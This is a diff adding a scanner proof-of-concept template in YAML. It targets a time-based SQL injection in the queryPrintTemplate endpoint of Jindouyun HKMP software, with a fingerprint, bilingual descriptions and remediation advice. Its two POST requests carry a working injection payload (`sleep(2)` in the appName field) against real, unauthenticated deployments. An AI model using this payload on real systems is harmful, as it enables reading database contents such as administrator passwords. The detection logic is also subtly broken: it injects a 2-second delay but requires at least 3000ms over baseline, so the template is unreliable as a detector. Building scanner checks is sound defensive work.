@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0436
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /admin/configApp/queryPrintTemplate
+    Headers: 'Content-Type: application/json'
+    PostData: '{"appId":"hkmp","data":{"adminUserCode":"test1234","adminUserName":"test1234","appName":"悟空POS Win版'' AND (SELECt 5 from (select(1))x) and ''zz''=''zz","configGroup":"1","mchId":"0001"},"deviceId":"hkmp","mchId":"hkmp","nonce":3621722933,"sign":"hkmp","timestamp":1719306504}'
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /admin/configApp/queryPrintTemplate
+    Headers: 'Content-Type: application/json'
+    PostData: '{"appId":"hkmp","data":{"adminUserCode":"test1234","adminUserName":"test1234","appName":"悟空POS Win版'' AND (SELECt 5 from (select(sleep(2)))x) and ''zz''=''zz","configGroup":"1","mchId":"0001"},"deviceId":"hkmp","mchId":"hkmp","nonce":3621722933,"sign":"hkmp","timestamp":1719306504}'
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 3000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金斗云HKMP智慧商业软件queryPrintTemplate存在SQL注入漏洞
+    Description: |-
+      金斗云HKMP智慧商业软件queryPrintTemplate存在SQL注入漏洞，未经身份验证攻击者可通过该漏洞数据库数据，如管理员账户密码等。
+      【判定依据（耗时基线）】第二步带延时 payload（`sleep(2)`），耗时 ≥ 第一步基线耗时 + 3000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+      目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 指纹：body="金斗云 Copyright"
+  en:
+    Name: SQL Injection Vulnerability in queryPrintTemplate of Jindouyun HKMP Smart Business Software
+    Description: |-
+      The queryPrintTemplate interface of Jindouyun HKMP Smart Business Software has a SQL injection vulnerability; an unauthenticated attacker can use this vulnerability to obtain database data, such as administrator account passwords.
+      [Judgment basis (time baseline)] The second step carries a time-delay payload (`sleep(2)`); it is judged successful when the elapsed time ≥ the step-one baseline elapsed time + 3000ms. The **measured elapsed time of non-injected requests in the same scan** is used as the baseline, adapting to the target and the network (an absolute threshold will surely cause false positives on slow networks).
+      Target-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target.
+    Solution: Use parameterized queries/prepared statements; perform type and whitelist validation on input; grant the database account least privilege; apply rate limiting and timeout control on the interface (to reduce the impact of heavy-load injection).
+    AffectedProducts: 'Fingerprint: body="金斗云 Copyright"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
